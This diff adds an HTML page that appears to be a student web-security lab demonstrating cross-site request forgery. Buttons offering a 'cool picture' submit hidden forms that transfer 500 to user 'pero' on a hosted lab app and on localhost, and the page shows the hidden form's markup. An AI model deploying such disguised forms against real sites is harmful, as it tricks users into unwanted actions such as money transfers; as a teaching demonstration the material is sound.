@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kul slike :)</title>
+</head>
+<body>
+    <img src="bait.jpeg" alt="bait image" height="600px">
+    <form action="https://web2-lab2-n32n.onrender.com/transfer" method="post" target="_blank">
+        <input type="hidden" name="target_username" value="pero">
+        <input type="hidden" name="amount" value="500">
+        <input type="submit" value="Skini kul sliku (pravi test)">
+    </form>
+
+    <form action="http://localhost:4080/transfer" method="post" target="_blank">
+        <input type="hidden" name="target_username" value="pero">
+        <input type="hidden" name="amount" value="500">
+        <input type="submit" value="Skini kul sliku (lokalni test)">
+    </form>
+
+    <p style="border: 1px solid black;">
+        Izgled skrivene forme:
+
+        <code style="white-space: pre;">
+            &lt;form action="http://localhost:4080/transfer" method="post" target="_blank"&gt;
+                &lt;input type="hidden" name="target_username" value="pero"&gt;
+                &lt;input type="hidden" name="amount" value="500"&gt;
+                &lt;input type="submit" value="Skini kul sliku"&gt;
+            &lt;/form&gt;
+        </code>
+    </p>
+</body>
+</html>
